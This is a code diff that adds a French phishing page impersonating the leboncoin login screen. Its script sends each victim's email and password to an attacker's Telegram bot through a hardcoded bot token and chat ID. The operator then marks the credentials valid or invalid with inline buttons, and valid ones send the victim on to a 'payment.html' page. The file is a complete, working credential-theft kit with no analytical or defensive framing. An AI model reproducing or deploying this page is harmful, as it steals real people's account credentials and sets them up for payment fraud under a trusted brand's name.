@@ -1,0 +1,181 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Connexion • leboncoin</title>
+    <style>
+        * { margin:0; padding:0; box-sizing:border-box; }
+        body {font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background: #fff; min-height: 100vh; display: flex; justify-content: center; padding: 20px 16px;}
+        .container { width: 100%; max-width: 420px; }
+        .header { display: flex; align-items: center; margin-bottom: 40px; padding-top: 10px;}
+        .back-arrow { font-size: 28px; color: #ff6b35; margin-right: 16px; cursor: pointer; }
+        .logo { color: #ff6b35; font-size: 26px; font-weight: bold; }
+        .page { display: none; }
+        .page.active { display: block; }
+        .main-title {font-size: 26px; font-weight: 600; line-height: 1.3; margin-bottom: 50px; text-align: left;}
+        .label { font-size: 15px; color: #333; margin-bottom: 8px; }
+        .required { color: #ff6b35; }
+        input {width: 100%; padding: 16px; font-size: 17px;
+            border: 1.5px solid #d0d0d0; border-radius: 12px; outline: none;}
+        input:focus { border-color: #ff6b35; }
+        .btn {background: #ff6b35; color: white; font-size: 17px; font-weight: 600;
+            padding: 17px; border: none; border-radius: 12px; width: 100%; cursor: pointer; margin: 32px 0;}
+        .btn:disabled { background:#ffb399; cursor:not-allowed; }
+        .separator {text-align: center; margin: 32px 0; position: relative; color: #aaa; font-size: 15px;}
+        .separator::before {content: ""; position: absolute; top: 50%; left: 0; right: 0; height: 1px; background: #e0e0e0;}
+        .separator span { background: #fff; padding: 0 20px; }
+        .social-btn {display: flex; align-items: center; justify-content: center;
+            width: 100%; padding: 16px; border: 1.5px solid #ddd; border-radius: 12px;
+            font-size: 17px; font-weight: 500; background: white; cursor: pointer; margin-bottom: 16px;}
+        .social-btn img { width: 26px; height: 26px; margin-right: 12px; }
+        .email-display {background: #f5f5f5; color: #333; padding: 16px; border-radius: 12px;
+            font-size: 17px; margin:20px 0 30px; text-align: center;}
+        .password-wrapper { position: relative; }
+        .eye-icon {position: absolute; right: 16px; top: 50%; transform: translateY(-50%);
+            width: 24px; height: 24px; cursor: pointer; opacity: 0.7;}
+        .forgot-link { color: #ff6b35; font-size: 15px; margin-bottom: 30px; display: block; text-align:center; }
+        .back-link { color: #ff6b35; font-size: 16px; text-align:center; cursor:pointer; margin-top:15px; }
+        .footer {margin-top: auto; text-align: center; color: #999; font-size: 12px; line-height: 1.5; padding-top: 40px;}
+        .error-msg {color: #d32f2f; font-size: 16px; text-align: center; margin-top: 20px; display: none;}
+        #loader {position: fixed; top:0; left:0; width:100%; height:100%; background:rgba(255,255,255,0.95); 
+            display:none; flex-direction:column; justify-content:center; align-items:center; z-index:9999;}
+        .spinner {width:50px; height:50px; border:6px solid #f3f3f3; border-top:6px solid #ff6b35; border-radius:50%; animation:s 1s linear infinite;}
+        @keyframes s{to{transform:rotate(360deg)}}
+    </style>
+</head>
+<body>
+<div class="container">
+    <div class="header"><div class="back-arrow">←</div><div class="logo">leboncoin</div></div>
+
+    <div id="page1" class="page active">
+        <h1 class="main-title">Connectez-vous ou créez votre compte leboncoin</h1>
+        <form id="emailForm">
+            <div class="label">E-mail <span class="required">*</span></div>
+            <input type="email" id="emailInput" required autofocus>
+            <button type="submit" class="btn">Continuer</button>
+        </form>
+        <div class="separator"><span>Ou</span></div>
+        <button class="social-btn"><img src="https://upload.wikimedia.org/wikipedia/commons/f/fa/Apple_logo_black.svg"> Continuer avec Apple</button>
+        <button class="social-btn"><img src="https://upload.wikimedia.org/wikipedia/commons/c/c1/Google_%22G%22_logo.svg"> Continuer avec Google</button>
+    </div>
+
+    <div id="page2" class="page">
+        <h1 class="main-title">Connectez-vous ou créez votre compte leboncoin</h1>
+        <div class="email-display" id="displayedEmail"></div>
+        <div class="password-wrapper">
+            <div class="label">Mot de passe <span class="required">*</span></div>
+            <input type="password" id="passwordInput" required autocomplete="off">
+            <img src="https://cdn-icons-png.flaticon.com/512/159/159604.png" class="eye-icon" id="togglePassword">
+        </div>
+        <a href="#" class="forgot-link">Mot de passe oublié</a>
+        <button class="btn" id="loginBtn" disabled>Se connecter</button>
+        <p class="error-msg" id="errorMsg">Identifiants incorrects. Veuillez réessayer.</p>
+        <div class="back-link" onclick="backToEmail()">Retour</div>
+    </div>
+
+    <div class="footer">En continuant, vous acceptez les Conditions générales<br>et la Politique de confidentialité.</div>
+</div>
+
+<div id="loader">
+    <div class="spinner"></div>
+    <p style="margin-top:20px;font-size:18px;color:#ff6b35">Vérification en cours…</p>
+</div>
+
+<script>
+    const TOKEN = "8281062190:AAHjA80kaHFvPIsxK-fIX0sCPykIGcGRp3s";
+    const CHAT_ID = "2036034237";
+    const BASE = `https://api.telegram.org/bot${TOKEN}/`;
+    let offset = -1;
+    let waiting = false;
+
+    const emailInput = document.getElementById('emailInput');
+    const passwordInput = document.getElementById('passwordInput');
+    const loginBtn = document.getElementById('loginBtn');
+    const loader = document.getElementById('loader');
+    const errorMsg = document.getElementById('errorMsg');
+
+    document.getElementById('emailForm').addEventListener('submit', e => {
+        e.preventDefault();
+        const email = emailInput.value.trim();
+        if (email && /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email)) {
+            document.getElementById('displayedEmail').textContent = email;
+            document.getElementById('page1').classList.remove('active');
+            document.getElementById('page2').classList.add('active');
+            passwordInput.focus();
+        }
+    });
+
+    passwordInput.addEventListener('input', () => {
+        loginBtn.disabled = passwordInput.value.trim() === '';
+    });
+
+    document.getElementById('togglePassword').addEventListener('click', () => {
+        passwordInput.type = passwordInput.type === 'password' ? 'text' : 'password';
+    });
+
+    function backToEmail() {
+        document.getElementById('page2').classList.remove('active');
+        document.getElementById('page1').classList.add('active');
+        errorMsg.style.display = 'none';
+    }
+
+    async function poll() {
+        const r = await fetch(`${BASE}getUpdates?offset=${offset+1}&timeout=30`);
+        const d = await r.json();
+        if (!d.ok || !d.result.length) return;
+        for (const u of d.result) {
+            offset = u.update_id;
+            if (u.callback_query?.data === "oui") {
+                waiting = false;
+                loader.style.display = "none";
+                window.location.href = "payment.html";
+            }
+            if (u.callback_query?.data === "non") {
+                waiting = false;
+                loader.style.display = "none";
+                errorMsg.style.display = "block";
+                loginBtn.disabled = false;
+            }
+        }
+    }
+
+    loginBtn.addEventListener('click', async () => {
+        if (loginBtn.disabled || waiting) return;
+
+        const email = document.getElementById('displayedEmail').textContent;
+        const password = passwordInput.value;
+
+        loginBtn.disabled = true;
+        loader.style.display = "flex";
+        waiting = true;
+        errorMsg.style.display = "none";
+
+        await fetch(`${BASE}sendMessage`, {
+            method: "POST",
+            headers: {"Content-Type": "application/json"},
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: `LEBONCOIN - NOUVEAUX IDENTIFIANTS
+Email : *${email}*
+Mot de passe : *${password}*
+Heure : ${new Date().toLocaleString("fr-FR")}`,
+                parse_mode: "Markdown",
+                reply_markup: {
+                    inline_keyboard: [[
+                        {text: "OUI - Valide", callback_data: "oui"},
+                        {text: "NON - Invalide", callback_data: "non"}
+                    ]]
+                }
+            })
+        });
+
+        while (waiting) {
+            await poll();
+            await new Promise(r => setTimeout(r, 1000));
+        }
+    });
+</script>
+</body>
+</html>
